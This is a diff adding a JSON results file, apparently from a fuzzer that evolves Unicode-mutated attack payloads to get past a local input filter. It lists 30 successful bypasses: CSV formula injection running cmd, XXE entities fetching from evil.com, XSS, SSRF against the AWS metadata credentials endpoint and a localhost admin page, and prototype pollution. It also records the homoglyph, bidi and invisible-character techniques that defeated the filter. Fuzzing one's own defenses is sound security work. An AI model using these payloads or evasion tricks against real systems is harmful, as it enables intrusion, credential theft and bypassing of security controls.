@@ -1,0 +1,784 @@
+{
+  "target": "http://127.0.0.1:9091",
+  "stats": {
+    "generations": 1,
+    "total_evals": 180,
+    "unique_bypasses": 30,
+    "by_category": {
+      "math_alphanum": 8,
+      "math_ops_supp": 7,
+      "var_sel_supp": 5,
+      "letterlike": 9,
+      "var_sel_bmp": 8,
+      "combining": 6,
+      "fullwidth": 3,
+      "math_ops": 3,
+      "bidi": 4,
+      "small_form": 4,
+      "cjk_compat": 5,
+      "pua": 2,
+      "tag_chars": 3,
+      "zero_width": 1,
+      "enclosed_alphanum": 2
+    },
+    "by_base_class": {
+      "csv-formula": 12,
+      "xxe-extern": 8,
+      "xss-marquee": 2,
+      "ssrf-aws": 3,
+      "proto-ctor": 1,
+      "proto-pollute": 2,
+      "ssrf-url": 2
+    },
+    "history": [
+      {
+        "gen": 0,
+        "avg_fitness": 0.222,
+        "best": 1.0,
+        "unique_bypasses_total": 19,
+        "new_this_gen": 19
+      },
+      {
+        "gen": 1,
+        "avg_fitness": 0.788,
+        "best": 1.0,
+        "unique_bypasses_total": 30,
+        "new_this_gen": 11
+      }
+    ]
+  },
+  "bypasses": [
+    {
+      "base_class": "csv-formula",
+      "base_payload": "=cmd|'/c calc'!A1",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "insert",
+          "category": "math_alphanum",
+          "position": 9,
+          "replace_char": ""
+        }
+      ],
+      "mutated_payload": "=cmd|'/c 𝙹calc'!A1",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "csv-formula",
+      "base_payload": "=cmd|'/c calc'!A1",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "suffix",
+          "category": "var_sel_supp",
+          "position": 16,
+          "replace_char": ""
+        },
+        {
+          "kind": "suffix",
+          "category": "math_alphanum",
+          "position": 11,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "math_ops_supp",
+          "position": 13,
+          "replace_char": "A"
+        }
+      ],
+      "mutated_payload": "=cmd|'/c calc'!⩂1󠄲𝑵",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "xxe-extern",
+      "base_payload": "<!DOCTYPE foo [<!ENTITY xxe SYSTEM \"http://evil.com/a\">]>",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "wrap",
+          "category": "letterlike",
+          "position": 43,
+          "replace_char": ""
+        },
+        {
+          "kind": "wrap",
+          "category": "math_alphanum",
+          "position": 24,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "var_sel_bmp",
+          "position": 39,
+          "replace_char": "/"
+        }
+      ],
+      "mutated_payload": "𝒛℺<!DOCTYPE foo [<!ENTITY xxe SYSTEM \"http:︋︋evil.com︋a\">]>ℏ𝗤",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "csv-formula",
+      "base_payload": "=cmd|'/c calc'!A1",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "suffix",
+          "category": "fullwidth",
+          "position": 17,
+          "replace_char": ""
+        },
+        {
+          "kind": "suffix",
+          "category": "math_ops",
+          "position": 9,
+          "replace_char": ""
+        },
+        {
+          "kind": "wrap",
+          "category": "combining",
+          "position": 6,
+          "replace_char": ""
+        }
+      ],
+      "mutated_payload": "̆=cmd|'/c calc'!A1ￌ∈͈",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "xxe-extern",
+      "base_payload": "<!DOCTYPE foo [<!ENTITY xxe SYSTEM \"http://evil.com/a\">]>",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "insert",
+          "category": "letterlike",
+          "position": 43,
+          "replace_char": ""
+        }
+      ],
+      "mutated_payload": "<!DOCTYPE foo [<!ENTITY xxe SYSTEM \"http://ℌevil.com/a\">]>",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "xss-marquee",
+      "base_payload": "<marquee onstart=alert(1)>",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "suffix",
+          "category": "small_form",
+          "position": 15,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "var_sel_bmp",
+          "position": 25,
+          "replace_char": " "
+        },
+        {
+          "kind": "wrap",
+          "category": "bidi",
+          "position": 21,
+          "replace_char": ""
+        }
+      ],
+      "mutated_payload": "‬<marquee︅onstart=alert(1)>﹮‫",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "xxe-extern",
+      "base_payload": "<!DOCTYPE foo [<!ENTITY xxe SYSTEM \"http://evil.com/a\">]>",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "insert",
+          "category": "var_sel_bmp",
+          "position": 37,
+          "replace_char": ""
+        },
+        {
+          "kind": "prefix",
+          "category": "combining",
+          "position": 13,
+          "replace_char": ""
+        },
+        {
+          "kind": "prefix",
+          "category": "cjk_compat",
+          "position": 50,
+          "replace_char": ""
+        }
+      ],
+      "mutated_payload": "來̄<!DOCTYPE foo [<!ENTITY xxe SYSTEM \"h︄ttp://evil.com/a\">]>",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "ssrf-aws",
+      "base_payload": "169.254.169.254/latest/meta-data/iam/security-credentials/",
+      "template": "/api/ping?host={}",
+      "mutations": [
+        {
+          "kind": "homoglyph_sub",
+          "category": "small_form",
+          "position": 34,
+          "replace_char": "s"
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "tag_chars",
+          "position": 1,
+          "replace_char": "m"
+        },
+        {
+          "kind": "prefix",
+          "category": "pua",
+          "position": 20,
+          "replace_char": ""
+        },
+        {
+          "kind": "prefix",
+          "category": "pua",
+          "position": 52,
+          "replace_char": ""
+        }
+      ],
+      "mutated_payload": "169.254.169.254/late﹭t/󠁔eta-data/ia󠁔/﹭ecurity-credential﹭/",
+      "fitness": 1.0,
+      "shield_http": 500
+    },
+    {
+      "base_class": "proto-ctor",
+      "base_payload": "constructor.prototype.isAdmin=1",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "wrap",
+          "category": "bidi",
+          "position": 7,
+          "replace_char": ""
+        },
+        {
+          "kind": "suffix",
+          "category": "cjk_compat",
+          "position": 4,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "small_form",
+          "position": 7,
+          "replace_char": "m"
+        }
+      ],
+      "mutated_payload": "⁩constructor.prototype.isAd﹔in=1⁩洞",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "proto-pollute",
+      "base_payload": "__proto__[isAdmin]=true",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "insert",
+          "category": "bidi",
+          "position": 14,
+          "replace_char": ""
+        },
+        {
+          "kind": "wrap",
+          "category": "math_ops",
+          "position": 21,
+          "replace_char": ""
+        },
+        {
+          "kind": "insert",
+          "category": "zero_width",
+          "position": 19,
+          "replace_char": ""
+        },
+        {
+          "kind": "wrap",
+          "category": "letterlike",
+          "position": 0,
+          "replace_char": ""
+        }
+      ],
+      "mutated_payload": "ℷ⊏__proto__[isAd‮min​]=true⋆ℐ",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "ssrf-url",
+      "base_payload": "http://127.0.0.1:8000/admin",
+      "template": "/api/ping?host={}",
+      "mutations": [
+        {
+          "kind": "prefix",
+          "category": "tag_chars",
+          "position": 0,
+          "replace_char": ""
+        },
+        {
+          "kind": "prefix",
+          "category": "combining",
+          "position": 26,
+          "replace_char": ""
+        }
+      ],
+      "mutated_payload": "̡󠀜http://127.0.0.1:8000/admin",
+      "fitness": 1.0,
+      "shield_http": 502
+    },
+    {
+      "base_class": "ssrf-url",
+      "base_payload": "http://127.0.0.1:8000/admin",
+      "template": "/api/ping?host={}",
+      "mutations": [
+        {
+          "kind": "insert",
+          "category": "math_ops_supp",
+          "position": 5,
+          "replace_char": ""
+        },
+        {
+          "kind": "prefix",
+          "category": "fullwidth",
+          "position": 22,
+          "replace_char": ""
+        }
+      ],
+      "mutated_payload": "ﾁhttp:⫨//127.0.0.1:8000/admin",
+      "fitness": 1.0,
+      "shield_http": 502
+    },
+    {
+      "base_class": "xxe-extern",
+      "base_payload": "<!DOCTYPE foo [<!ENTITY xxe SYSTEM \"http://evil.com/a\">]>",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "suffix",
+          "category": "math_ops_supp",
+          "position": 0,
+          "replace_char": ""
+        },
+        {
+          "kind": "wrap",
+          "category": "letterlike",
+          "position": 23,
+          "replace_char": ""
+        },
+        {
+          "kind": "wrap",
+          "category": "small_form",
+          "position": 31,
+          "replace_char": ""
+        }
+      ],
+      "mutated_payload": "﹒ℌ<!DOCTYPE foo [<!ENTITY xxe SYSTEM \"http://evil.com/a\">]>⨆ℯ﹬",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "csv-formula",
+      "base_payload": "=cmd|'/c calc'!A1",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "suffix",
+          "category": "math_ops_supp",
+          "position": 15,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "combining",
+          "position": 15,
+          "replace_char": "!"
+        }
+      ],
+      "mutated_payload": "=cmd|'/c calc'̹A1⪷",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "proto-pollute",
+      "base_payload": "__proto__[isAdmin]=true",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "suffix",
+          "category": "var_sel_bmp",
+          "position": 4,
+          "replace_char": ""
+        },
+        {
+          "kind": "insert",
+          "category": "bidi",
+          "position": 18,
+          "replace_char": ""
+        }
+      ],
+      "mutated_payload": "__proto__[isAdmin]‫=true︇",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "csv-formula",
+      "base_payload": "=cmd|'/c calc'!A1",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "wrap",
+          "category": "pua",
+          "position": 7,
+          "replace_char": ""
+        }
+      ],
+      "mutated_payload": "=cmd|'/c calc'!A1",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "csv-formula",
+      "base_payload": "=cmd|'/c calc'!A1",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "wrap",
+          "category": "cjk_compat",
+          "position": 11,
+          "replace_char": ""
+        },
+        {
+          "kind": "insert",
+          "category": "combining",
+          "position": 10,
+          "replace_char": ""
+        }
+      ],
+      "mutated_payload": "僚=cmd|'/c ̖calc'!A1郞",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "ssrf-aws",
+      "base_payload": "169.254.169.254/latest/meta-data/iam/security-credentials/",
+      "template": "/api/ping?host={}",
+      "mutations": [
+        {
+          "kind": "prefix",
+          "category": "cjk_compat",
+          "position": 36,
+          "replace_char": ""
+        }
+      ],
+      "mutated_payload": "列169.254.169.254/latest/meta-data/iam/security-credentials/",
+      "fitness": 1.0,
+      "shield_http": 502
+    },
+    {
+      "base_class": "xss-marquee",
+      "base_payload": "<marquee onstart=alert(1)>",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "homoglyph_sub",
+          "category": "letterlike",
+          "position": 23,
+          "replace_char": "l"
+        }
+      ],
+      "mutated_payload": "<marquee onstart=aⅇert(1)>",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "csv-formula",
+      "base_payload": "=cmd|'/c calc'!A1",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "suffix",
+          "category": "enclosed_alphanum",
+          "position": 17,
+          "replace_char": ""
+        }
+      ],
+      "mutated_payload": "=cmd|'/c calc'!A1⒰",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "csv-formula",
+      "base_payload": "=cmd|'/c calc'!A1",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "wrap",
+          "category": "cjk_compat",
+          "position": 1,
+          "replace_char": ""
+        }
+      ],
+      "mutated_payload": "嶺=cmd|'/c calc'!A1墳",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "csv-formula",
+      "base_payload": "=cmd|'/c calc'!A1",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "suffix",
+          "category": "var_sel_supp",
+          "position": 16,
+          "replace_char": ""
+        },
+        {
+          "kind": "insert",
+          "category": "tag_chars",
+          "position": 17,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "math_ops_supp",
+          "position": 13,
+          "replace_char": "A"
+        }
+      ],
+      "mutated_payload": "=cmd|'/c calc'!⫕1󠀖󠄷",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "csv-formula",
+      "base_payload": "=cmd|'/c calc'!A1",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "suffix",
+          "category": "math_alphanum",
+          "position": 11,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "math_ops_supp",
+          "position": 13,
+          "replace_char": "A"
+        }
+      ],
+      "mutated_payload": "=cmd|'/c calc'!⩯1𝚏",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "csv-formula",
+      "base_payload": "=cmd|'/c calc'!A1",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "suffix",
+          "category": "var_sel_supp",
+          "position": 16,
+          "replace_char": ""
+        },
+        {
+          "kind": "suffix",
+          "category": "math_alphanum",
+          "position": 11,
+          "replace_char": ""
+        },
+        {
+          "kind": "suffix",
+          "category": "enclosed_alphanum",
+          "position": 17,
+          "replace_char": ""
+        }
+      ],
+      "mutated_payload": "=cmd|'/c calc'!A1󠇆𝐆⑰",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "xxe-extern",
+      "base_payload": "<!DOCTYPE foo [<!ENTITY xxe SYSTEM \"http://evil.com/a\">]>",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "wrap",
+          "category": "letterlike",
+          "position": 43,
+          "replace_char": ""
+        },
+        {
+          "kind": "prefix",
+          "category": "math_ops_supp",
+          "position": 15,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "var_sel_bmp",
+          "position": 39,
+          "replace_char": "/"
+        }
+      ],
+      "mutated_payload": "⨴℔<!DOCTYPE foo [<!ENTITY xxe SYSTEM \"http:︀︀evil.com︀a\">]>℟",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "xxe-extern",
+      "base_payload": "<!DOCTYPE foo [<!ENTITY xxe SYSTEM \"http://evil.com/a\">]>",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "wrap",
+          "category": "letterlike",
+          "position": 43,
+          "replace_char": ""
+        },
+        {
+          "kind": "wrap",
+          "category": "math_alphanum",
+          "position": 24,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "var_sel_bmp",
+          "position": 39,
+          "replace_char": "/"
+        },
+        {
+          "kind": "wrap",
+          "category": "var_sel_supp",
+          "position": 29,
+          "replace_char": ""
+        }
+      ],
+      "mutated_payload": "󠇘𝜰⅊<!DOCTYPE foo [<!ENTITY xxe SYSTEM \"http:︊︊evil.com︊a\">]>⅏𝛁󠅲",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "ssrf-aws",
+      "base_payload": "169.254.169.254/latest/meta-data/iam/security-credentials/",
+      "template": "/api/ping?host={}",
+      "mutations": [
+        {
+          "kind": "wrap",
+          "category": "letterlike",
+          "position": 43,
+          "replace_char": ""
+        },
+        {
+          "kind": "wrap",
+          "category": "math_alphanum",
+          "position": 24,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "var_sel_bmp",
+          "position": 39,
+          "replace_char": "/"
+        }
+      ],
+      "mutated_payload": "𝖤ℸ169.254.169.254︂latest︂meta-data︂iam︂security-credentials︂ℾ𝕕",
+      "fitness": 1.0,
+      "shield_http": 500
+    },
+    {
+      "base_class": "xxe-extern",
+      "base_payload": "<!DOCTYPE foo [<!ENTITY xxe SYSTEM \"http://evil.com/a\">]>",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "wrap",
+          "category": "letterlike",
+          "position": 43,
+          "replace_char": ""
+        },
+        {
+          "kind": "wrap",
+          "category": "math_alphanum",
+          "position": 24,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "var_sel_bmp",
+          "position": 39,
+          "replace_char": "/"
+        },
+        {
+          "kind": "prefix",
+          "category": "var_sel_bmp",
+          "position": 0,
+          "replace_char": ""
+        }
+      ],
+      "mutated_payload": "︀𝚈ℐ<!DOCTYPE foo [<!ENTITY xxe SYSTEM \"http:︍︍evil.com︍a\">]>℡𝓹",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "csv-formula",
+      "base_payload": "=cmd|'/c calc'!A1",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "suffix",
+          "category": "fullwidth",
+          "position": 17,
+          "replace_char": ""
+        },
+        {
+          "kind": "suffix",
+          "category": "var_sel_supp",
+          "position": 10,
+          "replace_char": ""
+        },
+        {
+          "kind": "wrap",
+          "category": "combining",
+          "position": 6,
+          "replace_char": ""
+        }
+      ],
+      "mutated_payload": "ͪ=cmd|'/c calc'!A1３󠄫̈́",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "xxe-extern",
+      "base_payload": "<!DOCTYPE foo [<!ENTITY xxe SYSTEM \"http://evil.com/a\">]>",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "homoglyph_sub",
+          "category": "math_ops",
+          "position": 37,
+          "replace_char": "a"
+        }
+      ],
+      "mutated_payload": "<!DOCTYPE foo [<!ENTITY xxe SYSTEM \"http://evil.com/∈\">]>",
+      "fitness": 1.0,
+      "shield_http": 200
+    }
+  ]
+}
